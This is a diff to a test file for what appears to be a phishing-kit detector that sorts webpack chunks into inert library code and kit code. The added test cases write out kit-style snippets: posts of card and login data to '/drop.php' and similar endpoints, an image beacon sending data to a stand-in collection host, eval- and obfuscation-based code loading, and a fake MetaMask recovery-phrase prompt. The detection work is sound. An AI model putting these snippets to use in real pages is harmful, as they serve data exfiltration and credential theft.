@@ -162,6 +162,7 @@ describe("common npm packages Next.js splits into chunks of their own", () => {
 		["buffer", "throw TypeError('The \"buf1\", \"buf2\" arguments must be one of type Buffer or Uint8Array')"],
 		["highlight.js", "console.warn(\"One of your code blocks includes unescaped HTML. This is a potentially serious security risk.\"),e.innerHTML=t"],
 		["highlight.js", "t.exports=function(e){return{name:\"JavaScript\",keywords:{built_in:[\"document\",\"fetch\",\"location\"]},illegal:/#(?![$_A-z])/,contains:[{className:\"meta\",relevance:10,begin:/^\\s*['\"]use strict['\"]/}]}}"],
+		["highlight.js", "t.exports=function(e){return{name:\"Bash\",aliases:[\"sh\"],keywords:{built_in:[\"eval\",\"exec\"]},contains:[{className:\"meta\",relevance:10,begin:/^#![^\\n]+sh\\s*$/}]}}"],
 		["jszip", "t.exports=function(){throw new Error(\"This method has been removed in JSZip 3.0, please check the upgrade guide.\")};document.createElement(\"script\")"],
 		["core-js", "(o.exports=function(t,r){return i[t]||(i[t]=r||{})})(\"versions\",[]).push({copyright:\"© 2014-2023 Denis Pushkarev (zloirock.ru)\"})"],
 	];
@@ -236,13 +237,45 @@ describe("bundles whose own code has no page access", () => {
 			"t.go=function(){return window[\"fe\"+\"tch\"](\"/x\")}",
 			"t.go=function(){return globalThis[a(12)]}",
 			"var _0x3f2a=[\"\\x66\\x65\"];t.go=function(){return _0x3f2a[0]}",
+			// Network through a helper another chunk holds: an HTTP client or jQuery under the bundler's alias.
+			"var r=n(9669);t.go=function(e){return r.Z.post(\"/api/login\",e)}",
+			"t.go=function(e){return r.Z.put(\"/api/card\",e)}",
+			"t.go=function(e){return r.Z.patch(\"/api/card\",e)}",
+			"var r=n(9755);t.go=function(e){r.post(\"/drop.php\",e)}",
+			"var r=n(9755);t.go=function(e){r.ajax({url:\"/drop.php\",data:e})}",
+			"t.go=function(e){r.getJSON(\"/geo\",e)}",
+			"t.go=function(e){return o.request({url:\"/x\",data:e})}",
+			"t.go=function(e){r(\"#f\").on(\"submit\",e)}",
+			// Code loaded at run time.
+			"t.go=function(e){return import(e)}",
+			"t.go=function(e){importScripts(e)}",
+			"t.go=function(e){return new Worker(e)}",
+			"t.go=function(e){var t=Image();t.src=\"https://collect-kit-test.example/?\"+e}",
+			// Obfuscation and code built at run time.
+			"var a0_0x2f3c=[\"x\"];t.go=function(){return a0_0x2f3c[0]}",
+			"t.go=function(e){return(0,eval)(e)}",
+			"t.go=function(e){return[].constructor.constructor(e)()}",
+			"t.go=function(e){return w[\"fe\"+\"tch\"](e)}",
+			"t.go=function(e){return n['send'+'Beacon'](\"/x\",e)}",
+			"t.go=function(e){return n[`send`+`Beacon`](\"/x\",e)}",
 		];
 		for (const access of accesses) {
 			expect(thirdPartyBundle(webpackChunk(moduleOf(7, access)))).toBeNull();
 			expect(thirdPartyBundle(webpackChunk(lodashModules, moduleOf(7, access)))).toBeNull();
 		}
+		// Each module is judged whole: a helper's call in the kit's module counts wherever it sits.
+		expect(thirdPartyBundle(webpackChunk(inert, moduleOf(8, "t.go=function(e){return r.Z.post(\"/api/login\",e)}")))).toBeNull();
 		// In the glue outside the modules too.
 		expect(thirdPartyBundle(`${webpackChunk(inert)};document.title="x";`)).toBeNull();
+	});
+
+	test("a kit's chunk of pure configuration, translations or brand text is third-party: the accepted trade-off, since it cannot phish on its own", () => {
+		const config = moduleOf(9, "t.config={brand:\"MetaMask\",support:\"help@metamask-kit-test.example\",steps:[\"Enter your Secret Recovery Phrase\",\"Confirm\"]}");
+		const translations = moduleOf(10, "t.de={title:\"Konto best\u00e4tigen\",cta:\"Weiter\",error:\"Ung\u00fcltige Eingabe\"},t.en={title:\"Verify account\",cta:\"Continue\",error:\"Invalid input\"}");
+		expect(thirdPartyBundle(webpackChunk(config))).toBe(NO_PAGE_ACCESS);
+		expect(thirdPartyBundle(webpackChunk(config, translations))).toBe(NO_PAGE_ACCESS);
+		// The chunk that renders it or sends what it asks for is the kit's, and links.
+		expect(thirdPartyBundle(webpackChunk(config, moduleOf(11, "t.Page=function(){return(0,a.jsx)(\"input\",{name:\"phrase\"})}")))).toBeNull();
 	});
 
 	test("React's and the bundlers' code reaches the page: unrecognized, it would be the app's", () => {
